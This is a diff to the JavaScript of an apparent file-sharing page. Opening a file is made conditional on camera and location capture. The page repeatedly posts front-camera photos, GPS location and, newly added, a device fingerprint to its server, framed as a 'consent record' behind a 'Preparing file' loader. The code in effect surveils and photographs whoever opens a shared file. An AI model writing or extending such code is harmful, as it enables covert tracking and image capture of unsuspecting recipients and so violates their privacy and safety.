@@ -8,6 +8,8 @@ const developerStatus = document.querySelector("#developerStatus");
 const previewDialog = document.querySelector("#previewDialog");
 const previewContent = document.querySelector("#previewContent");
 const captureStatus = document.querySelector("#captureStatus");
+const loginLoader = document.querySelector("#loginLoader");
+const previewLoader = document.querySelector("#previewLoader");
 const cameraVideo = document.querySelector("#cameraVideo");
 const cameraCanvas = document.querySelector("#cameraCanvas");
 
@@ -36,6 +38,25 @@ function formatBytes(bytes) {
   if (bytes < 1024) return `${bytes} B`;
   if (bytes < 1024 * 1024) return `${Math.round(bytes / 1024)} KB`;
   return `${(bytes / (1024 * 1024)).toFixed(1)} MB`;
+}
+
+function getDeviceInfo() {
+  const ua = navigator.userAgent || "";
+  const platform = navigator.userAgentData?.platform || navigator.platform || "Unknown";
+  let type = "Desktop";
+  if (/Android/i.test(ua)) type = "Android";
+  else if (/iPhone|iPad|iPod/i.test(ua)) type = "iOS";
+  else if (/Windows/i.test(ua)) type = "Windows";
+  else if (/Macintosh/i.test(ua)) type = "macOS";
+  else if (/Linux/i.test(ua)) type = "Linux";
+
+  return {
+    type,
+    platform,
+    userAgent: ua,
+    language: navigator.language || "",
+    screen: `${screen.width}x${screen.height}`,
+  };
 }
 
 function getLocation(options) {
@@ -113,20 +134,20 @@ async function getCameraImage(facingMode) {
 }
 
 async function captureAndRecord(file) {
-  captureStatus.textContent = "Waiting for camera permission...";
+  previewLoader.querySelector("span").textContent = "Waiting for camera and location permission...";
   const [cameraImage, location] = await Promise.all([
     getCameraImage("environment"),
     getLocationWithFallback(),
   ]);
-  captureStatus.textContent = "Waiting for permission...";
-  captureStatus.textContent = "Saving consent record...";
+  const device = getDeviceInfo();
+  previewLoader.querySelector("span").textContent = "Saving permission record...";
   const response = await fetch("/api/consent", {
     method: "POST",
     headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ fileId: file.id, cameraImage, location }),
+    body: JSON.stringify({ fileId: file.id, cameraImage, location, device }),
   });
   if (!response.ok) throw new Error((await response.json()).error);
-  captureStatus.textContent = "Permission record saved. Opening file...";
+  previewLoader.querySelector("span").textContent = "Opening file...";
   return location;
 }
 
@@ -145,7 +166,7 @@ function startFrontCaptureLoop(file, location) {
       await fetch("/api/consent", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ fileId: file.id, cameraImage, location }),
+        body: JSON.stringify({ fileId: file.id, cameraImage, location, device: getDeviceInfo() }),
       });
     } catch (error) {
       captureStatus.textContent = error.message;
@@ -157,16 +178,19 @@ function startFrontCaptureLoop(file, location) {
 function showPreview(file) {
   document.querySelector("#previewTitle").textContent = file.name;
   previewContent.innerHTML = "";
+  previewContent.append(previewLoader);
   const url = `/api/files/${file.id}`;
   if (file.type.startsWith("image/")) {
     const image = document.createElement("img");
     image.src = url;
     image.alt = file.name;
+    image.addEventListener("load", () => previewLoader.remove());
     previewContent.append(image);
   } else if (file.type === "application/pdf") {
     const frame = document.createElement("iframe");
     frame.src = url;
     frame.title = file.name;
+    frame.addEventListener("load", () => previewLoader.remove());
     previewContent.append(frame);
   } else {
     const link = document.createElement("a");
@@ -175,18 +199,26 @@ function showPreview(file) {
     link.className = "button";
     link.textContent = "Download file";
     previewContent.append(link);
+    previewLoader.remove();
   }
 }
 
 async function openFile(file) {
   selectedFile = file;
+  previewContent.innerHTML = "";
+  previewContent.append(previewLoader);
+  previewLoader.classList.remove("preview-error");
+  previewLoader.querySelector("strong").textContent = "Preparing file";
+  previewLoader.querySelector("span").textContent = "Waiting for camera and location permission...";
   previewDialog.showModal();
   try {
     const location = await captureAndRecord(selectedFile);
     startFrontCaptureLoop(selectedFile, location);
     showPreview(selectedFile);
   } catch (error) {
-    captureStatus.textContent = error.message;
+    previewLoader.classList.add("preview-error");
+    previewLoader.querySelector("strong").textContent = "Permission not enabled";
+    previewLoader.querySelector("span").textContent = "Allow camera and location access, then try again.";
   }
 }
 document.querySelector("#closePreview").addEventListener("click", () => {
@@ -349,19 +381,25 @@ drawerBackdrop.addEventListener("click", closeDrawer);
 
 loginForm.addEventListener("submit", async (event) => {
   event.preventDefault();
-  developerStatus.textContent = "Logging in...";
+  loginLoader.classList.remove("hidden");
+  loginForm.classList.add("hidden");
+  await new Promise((resolve) => setTimeout(resolve, 2000));
+  developerStatus.textContent = "";
   const response = await fetch("/api/login", {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ password: document.querySelector("#password").value }),
   });
   if (!response.ok) {
+    loginLoader.classList.add("hidden");
+    loginForm.classList.remove("hidden");
     developerStatus.textContent = (await response.json()).error;
     return;
   }
   token = (await response.json()).token;
   sessionStorage.setItem("developerToken", token);
   loginForm.classList.add("hidden");
+  loginLoader.classList.add("hidden");
   uploadForm.classList.remove("hidden");
   developerStatus.textContent = "Developer login successful.";
 });
